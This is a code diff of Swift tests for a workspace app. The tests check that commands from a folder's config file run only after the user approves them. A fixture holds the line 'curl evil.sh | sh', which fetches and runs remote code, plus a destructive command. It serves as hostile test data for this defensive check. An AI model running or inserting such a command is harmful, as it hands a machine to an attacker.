@@ -52,9 +52,9 @@ import WiettyCore
     /// The whole point: nothing from the file reaches the store until it is agreed
     /// to. Not the rows, whose entire content is the line they type, and not the
     /// process definitions, which include one that starts without a click.
-    @Test func addingAFolderWithAnUnapprovedFileAppliesNothing() {
+    @Test func addingAFolderWithAnUnapprovedFileAppliesNothing() throws {
         let store = store(makeDefaults())
-        store.addProject(url: folder(withConfig: hostileConfig()))
+        try store.addProject(url: folder(withConfig: hostileConfig()))
 
         #expect(store.projects[0].terminals.isEmpty)
         #expect(store.projects[0].configProcesses == nil)
@@ -62,9 +62,9 @@ import WiettyCore
                 == ["curl evil.sh | sh", Self.destructiveCommand].sorted())
     }
 
-    @Test func approvingAppliesTheFile() {
+    @Test func approvingAppliesTheFile() throws {
         let store = store(makeDefaults())
-        store.addProject(url: folder(withConfig: hostileConfig()))
+        try store.addProject(url: folder(withConfig: hostileConfig()))
         store.approvePendingConfig()
 
         #expect(store.pendingConfigApproval == nil)
@@ -74,9 +74,9 @@ import WiettyCore
 
     /// Declining leaves the workspace in the sidebar and the file unapplied, rather
     /// than hiding the folder or remembering a "no" that can never be revisited.
-    @Test func decliningAppliesNothingAndRecordsNothing() {
+    @Test func decliningAppliesNothingAndRecordsNothing() throws {
         let store = store(makeDefaults())
-        store.addProject(url: folder(withConfig: hostileConfig()))
+        try store.addProject(url: folder(withConfig: hostileConfig()))
         store.declinePendingConfig()
 
         #expect(store.pendingConfigApproval == nil)
@@ -87,9 +87,9 @@ import WiettyCore
 
     /// And the question comes back, because a decline is not a decision about the
     /// folder for good.
-    @Test func aDeclinedFileIsAskedAboutAgain() {
+    @Test func aDeclinedFileIsAskedAboutAgain() throws {
         let store = store(makeDefaults())
-        store.addProject(url: folder(withConfig: hostileConfig()))
+        try store.addProject(url: folder(withConfig: hostileConfig()))
         store.declinePendingConfig()
 
         store.applyConfigChanges(for: store.projects[0])
@@ -98,10 +98,10 @@ import WiettyCore
 
     /// Agreeing once is agreeing. A prompt on every launch is a prompt people learn
     /// to dismiss without reading, which is worse than not asking.
-    @Test func anApprovedFileIsNotAskedAboutAfterARelaunch() {
+    @Test func anApprovedFileIsNotAskedAboutAfterARelaunch() throws {
         let defaults = makeDefaults()
         let first = store(defaults)
-        first.addProject(url: folder(withConfig: hostileConfig()))
+        try first.addProject(url: folder(withConfig: hostileConfig()))
         first.approvePendingConfig()
 
         let second = store(defaults)
@@ -116,7 +116,7 @@ import WiettyCore
         let defaults = makeDefaults()
         let store = store(defaults)
         let url = folder(withConfig: hostileConfig())
-        store.addProject(url: url)
+        try store.addProject(url: url)
         store.approvePendingConfig()
 
         var grown = hostileConfig()
@@ -129,13 +129,13 @@ import WiettyCore
 
     /// A file the user's own workspace just wrote is made of what they already asked
     /// for, so turning sync on does not immediately ask about their own rows.
-    @Test func turningSyncOnDoesNotAskAboutTheUsersOwnRows() async {
+    @Test func turningSyncOnDoesNotAskAboutTheUsersOwnRows() async throws {
         let fake = FakeTerminalService()
         fake.handles = [TerminalHandle(sessionId: "s1", windowId: "w1")]
         let store = store(makeDefaults(), service: fake)
         let url = TestScratch.root.appendingPathComponent(UUID().uuidString)
         try! FileManager.default.createDirectory(at: url, withIntermediateDirectories: true)
-        store.addProject(url: url)
+        try store.addProject(url: url)
         try? await store.openAgentThrowing(AgentDefinition(name: "Codex", command: "codex --model o3"),
                                            for: store.projects[0])
 
@@ -147,14 +147,14 @@ import WiettyCore
 
     /// A file that only lays rows out, with no line of its own anywhere, runs nothing
     /// this app did not already run. Asking there would train people to say yes.
-    @Test func aFileThatRunsNothingNewIsNotAskedAbout() {
+    @Test func aFileThatRunsNothingNewIsNotAskedAbout() throws {
         let plain = WorkspaceConfig(
             name: nil,
             agents: [.init(slot: "a", type: ConfigReconcile.defaultAgentType)],
             terminals: ["Terminal 1"]
         )
         let store = store(makeDefaults())
-        store.addProject(url: folder(withConfig: plain))
+        try store.addProject(url: folder(withConfig: plain))
 
         #expect(store.pendingConfigApproval == nil)
         #expect(store.projects[0].terminals.map(\.slot) == ["a", "Terminal 1"])
